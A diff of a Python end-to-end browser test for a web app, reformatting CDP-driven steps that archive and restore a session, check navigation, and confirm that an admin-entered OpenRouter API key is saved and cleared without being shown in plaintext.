+            assert any(s["space_id"] == created_sid for s in ana.get("/api/spaces").json()), (
+                "H8: Cancel still archived session!"
+            )
 
-            cdp.eval("document.querySelector('.session-item.is-active button[aria-label=\"Archive session\"]')?.click()")
+            cdp.eval(
+                "document.querySelector('.session-item.is-active button[aria-label=\"Archive session\"]')?.click()"
+            )
             time.sleep(0.15)
-            cdp.eval("[...document.querySelectorAll('[data-testid=\"conclave-confirm\"] button')].find(b => b.textContent === 'Archive')?.click()")
+            cdp.eval(
+                "[...document.querySelectorAll('[data-testid=\"conclave-confirm\"] button')].find(b => b.textContent === 'Archive')?.click()"
+            )
             archived_done = False
             for _ in range(25):
                 if not any(s["space_id"] == created_sid for s in ana.get("/api/spaces").json()):
@@ -874,16 +1028,21 @@ def test_personal_sessions_working_idle_swr_and_openrouter_admin_ui():
                 time.sleep(0.15)
             assert archived_done, "Confirmed archive did not hide session"
 
-            # Open Archived sessions and click Restore!
-            cdp.eval("([...document.querySelectorAll('nav.nav button')].find(b => b.textContent.includes('Archived sessions')))?.click()")
+            cdp.eval(
+                "([...document.querySelectorAll('nav.nav button')].find(b => b.textContent.includes('Archived sessions')))?.click()"
+            )
             restored_btn = False
             for _ in range(25):
-                if cdp.eval("Boolean([...document.querySelectorAll('nav.nav button')].find(b => b.textContent.trim() === 'Restore'))"):
+                if cdp.eval(
+                    "Boolean([...document.querySelectorAll('nav.nav button')].find(b => b.textContent.trim() === 'Restore'))"
+                ):
                     restored_btn = True
                     break
                 time.sleep(0.15)
             assert restored_btn, "H8: Restore button did not appear under Archived sessions"
-            cdp.eval("([...document.querySelectorAll('nav.nav button')].find(b => b.textContent.trim() === 'Restore'))?.click()")
+            cdp.eval(
+                "([...document.querySelectorAll('nav.nav button')].find(b => b.textContent.trim() === 'Restore'))?.click()"
+            )
             restored_ok = False
             for _ in range(25):
                 if any(s["space_id"] == created_sid for s in ana.get("/api/spaces").json()):
@@ -892,17 +1051,21 @@ def test_personal_sessions_working_idle_swr_and_openrouter_admin_ui():
                 time.sleep(0.15)
             assert restored_ok, "H8: Restore did not unarchive session"
 
-            # Smooth SWR navigation across Inbox -> Automations -> back to personal session (no jarring "Loading…" text!).
-            cdp.eval("([...document.querySelectorAll('nav.nav button')].find(b => b.textContent.trim().startsWith('Inbox')))?.click()")
+            cdp.eval(
+                "([...document.querySelectorAll('nav.nav button')].find(b => b.textContent.trim().startsWith('Inbox')))?.click()"
+            )
             time.sleep(0.35)
             assert "Loading inbox" not in (cdp.eval("document.body.innerText || ''"))
-            cdp.eval("([...document.querySelectorAll('nav.nav button')].find(b => b.textContent.includes('Automations')))?.click()")
+            cdp.eval(
+                "([...document.querySelectorAll('nav.nav button')].find(b => b.textContent.includes('Automations')))?.click()"
+            )
             time.sleep(0.35)
-            cdp.eval("([...document.querySelectorAll('.page-tab')].find(b => b.textContent.includes('Skills')))?.click()")
+            cdp.eval(
+                "([...document.querySelectorAll('.page-tab')].find(b => b.textContent.includes('Skills')))?.click()"
+            )
             time.sleep(0.35)
             assert "Loading skills" not in (cdp.eval("document.body.innerText || ''"))
 
-            # Switch to Frank (platform_admin) -> Admin config -> Platform -> test write-only OpenRouter key UI.
             cdp.eval("localStorage.setItem('conclave.user', 'frank'); location.reload();")
             admin_ready = False
             for _ in range(40):
@@ -913,15 +1076,21 @@ def test_personal_sessions_working_idle_swr_and_openrouter_admin_ui():
                     break
                 time.sleep(0.2)
             assert admin_ready, "Admin config button did not appear for frank"
-            cdp.eval("([...document.querySelectorAll('nav.nav button')].find(b => b.textContent.includes('Admin config')))?.click()")
+            cdp.eval(
+                "([...document.querySelectorAll('nav.nav button')].find(b => b.textContent.includes('Admin config')))?.click()"
+            )
             plat_ready = False
             for _ in range(30):
-                if cdp.eval("Boolean([...document.querySelectorAll('button')].find(b => b.textContent.includes('Platform')))"):
+                if cdp.eval(
+                    "Boolean([...document.querySelectorAll('button')].find(b => b.textContent.includes('Platform')))"
+                ):
                     plat_ready = True
                     break
                 time.sleep(0.2)
             assert plat_ready, "Platform tab did not render"
-            cdp.eval("([...document.querySelectorAll('button')].find(b => b.textContent.includes('Platform')))?.click()")
+            cdp.eval(
+                "([...document.querySelectorAll('button')].find(b => b.textContent.includes('Platform')))?.click()"
+            )
             time.sleep(0.4)
 
             if key_steps:
@@ -937,26 +1106,36 @@ def test_personal_sessions_working_idle_swr_and_openrouter_admin_ui():
                       return true;
                     }})()"""
                 )
-                cdp.eval("([...document.querySelectorAll('button')].find(b => b.textContent.trim() === 'Save key'))?.click()")
+                cdp.eval(
+                    "([...document.querySelectorAll('button')].find(b => b.textContent.trim() === 'Save key'))?.click()"
+                )
                 saved_ok = False
                 for _ in range(25):
                     txt = cdp.eval("document.body.innerText || ''")
-                    assert secret_val not in txt, "SECURITY VIOLATION: plaintext OpenRouter API key rendered in DOM!"
+                    assert secret_val not in txt, (
+                        "SECURITY VIOLATION: plaintext OpenRouter API key rendered in DOM!"
+                    )
                     if "9877" in txt or "8877" in txt:
                         saved_ok = True
                         break
                     time.sleep(0.2)
                 assert saved_ok, "OpenRouter secret hint did not appear after Save key"
 
-                # Clear the stored OpenRouter key cleanly via UI!
-                cdp.eval("([...document.querySelectorAll('button')].find(b => b.textContent.includes('Clear stored key')))?.click()")
+                cdp.eval(
+                    "([...document.querySelectorAll('button')].find(b => b.textContent.includes('Clear stored key')))?.click()"
+                )
                 time.sleep(0.4)
                 sec_after = frank.get("/api/admin/provider-secrets").json()["openrouter"]
                 assert sec_after["source"] != "stored", f"Expected stored key cleared, got {sec_after}"
 
-            assert not cdp.console_errors and not cdp.exceptions, f"Console/JS errors: {cdp.console_errors} {cdp.exceptions}"
-            err_404s = [(st, u) for st, u in cdp.failed_urls if st == 404 and u.startswith(EDGE)
-                        and "/api/send-checks/" not in u]  # that answer means "not yours to see", and the page shows nothing
+            assert not cdp.console_errors and not cdp.exceptions, (
+                f"Console/JS errors: {cdp.console_errors} {cdp.exceptions}"
+            )
+            err_404s = [
+                (st, u)
+                for st, u in cdp.failed_urls
+                if st == 404 and u.startswith(EDGE) and "/api/send-checks/" not in u
+            ]
             assert not err_404s, f"Unexpected 404s during nav: {err_404s}"
     finally:
         if created_sid:
